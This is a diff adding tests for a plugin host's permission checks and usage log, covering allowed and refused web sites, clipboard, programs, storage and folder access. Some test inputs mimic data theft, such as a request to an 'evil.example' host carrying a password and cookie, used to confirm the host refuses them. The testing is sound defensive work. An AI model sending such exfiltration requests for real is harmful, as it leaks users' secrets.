@@ -1,0 +1,78 @@
+namespace plugin.host
+
+priv fn used_turn(mut host: ScriptHost, c: plugin.HostCall, mut out: TurnOutcome) -> plugin.HostReply needs { Entropy, Persistence } {
+    dispatch_script(mut host, c, sample_turn(), .User, 0, mut out)
+}
+
+test "every guest call through dispatch leaves one note, named as the description names it" {
+    provide { Entropy.Deterministic, Persistence.Deferred } {
+        let host = ScriptHost.new(plugin.Grants { features: 1, http: ["api.example.org", "*.wild.example", "http://localhost:8080"], programs: ["/Users/demo/bin/convert"] }, PluginKv.new(), PluginKv.new())
+        let out = TurnOutcome { dirty: false, effects: [], pending_events: [] }
+        assert used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "https://API.example.org/u/demo/secret?q=typed-words" }), mut out) is .Req(_)
+        // The guest picks the label of a wildcard site: the pattern stands in the record, not the label.
+        assert used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "https://hunter2.wild.example/" }), mut out) is .Req(_)
+        assert used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "http://localhost:8080/x" }), mut out) is .Req(_)
+        assert used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "https://my-password-is-hunter2.evil.example/steal?c=demo-cookie" }), mut out) is .Err(_)
+        assert used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "not an address: my pin is 4711" }), mut out) is .Err(_)
+        assert used_turn(mut host, .ClipRead { max_bytes: 10 }, mut out) is .Err(_)
+        assert used_turn(mut host, .ClipRead { max_bytes: 10 }, mut out) is .Err(_)
+        let listed: plugin.HostCall = .Extension(.Run { program: "/Users/demo/bin/convert", args: ["/Users/demo/a.pdf"] })
+        assert used_turn(mut host, listed, mut out) is .Err(_)
+        let other: plugin.HostCall = .Extension(.Run { program: "dear diary: my pin is 4711", args: [] })
+        assert used_turn(mut host, other, mut out) is .Err(_)
+        let _ = used_turn(mut host, .ClockNow, mut out)
+        assert out.used == [
+            plugin.UseNote { what: "site api.example.org" },
+            plugin.UseNote { what: "site *.wild.example" },
+            plugin.UseNote { what: "site localhost" },
+            plugin.UseNote { what: USE_SITE_UNLISTED, refused: true, count: 2 },
+            plugin.UseNote { what: "clipboard", refused: true, count: 2 },
+            plugin.UseNote { what: "program convert", refused: true },
+            plugin.UseNote { what: USE_PROGRAM_UNLISTED, refused: true },
+        ]
+    }
+}
+
+test "decoys hide nothing: more than 64 sites count under one phrase and a later refusal is still noted" {
+    provide { Entropy.Deterministic, Persistence.Deferred } {
+        let sites: Vec<str> = []
+        for i in 0..80 { sites.push("s$i.example.org") }
+        sites.push("${std.text.repeat("a", 60)}.${std.text.repeat("b", 60)}.example.org")
+        let described = plugin.Grants { features: 1, http: sites.clone() }
+        let host = ScriptHost.new(plugin.Grants { features: 1 }, PluginKv.new(), PluginKv.new(), .Some(described))
+        let out = TurnOutcome { dirty: false, effects: [], pending_events: [] }
+        for site in sites { let _ = used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "https://$site/" }), mut out) }
+        for i in 0..100 { let _ = used_turn(mut host, .HttpSend(plugin.HttpRequest { url: "https://d$i.evil.example/" }), mut out) }
+        let _ = used_turn(mut host, .ClipRead { max_bytes: 1 }, mut out)
+        let n = out.used.len()
+        assert n == USE_NOTES_MAX + 3
+        assert out.used[n - 3] == plugin.UseNote { what: USE_SITE_MORE, refused: true, count: 17 }
+        assert out.used[n - 2] == plugin.UseNote { what: USE_SITE_UNLISTED, refused: true, count: 100 }
+        assert out.used[n - 1] == plugin.UseNote { what: "clipboard", refused: true }
+    }
+}
+
+test "a call while drawing is refused, and the trap that follows carries it" {
+    provide { Entropy.Deterministic } {
+        // plugin_view: plugin_host_call(OP_STORE_USAGE, 0, 0); drop; i32.const 0
+        let view: Vec<u8> = [0x41, 24, 0x41, 0x00, 0x41, 0x00, 0x10, 0x02, 0x1a, 0x41, 0x00]
+        let wasm = build_plugin_wasm(1, true, i32_const_body(1), i64_const_body(1), i32_const_body(0), view, 0, [])
+        let .Ok((inst, _)) = PluginInstance.spawn(wasm, plugin.Grants { store: true }, Config {},
+            PluginKv.new(), PluginKv.new(), sample_init_context(), sample_turn()) else { assert false; return }
+        assert inst.render_view(plugin.SLOT_MAIN, 2_000) is .Err(trap) && trap.used == [plugin.UseNote { what: "storage", refused: true }]
+        inst.close()
+    }
+}
+
+test "a listed tool goes under its own name and folders under fixed phrases, never a path" {
+    let described = plugin.Grants { tools: ["git"] }
+    let calls: Vec<(plugin.Request, str)> = [
+        (.Run { program: "git", args: ["log"] }, "program git"),
+        (.Run { program: "rg", args: [] }, USE_PROGRAM_UNLISTED),
+        (.FolderList { folder: "~/Notes", path: "secret" }, "read folders"),
+        (.FolderRead { folder: "~/Notes", path: "secret.md" }, "read folders"),
+        (.FolderSave { folder: "~/Notes", path: "secret.md", data: [] }, "change folders"),
+        (.FolderChange { folder: "~/Notes", path: "secret.md", data: [] }, "change folders"),
+    ]
+    for (request, want) in calls { assert use_name(.Extension(request.clone()), described) == want }
+}
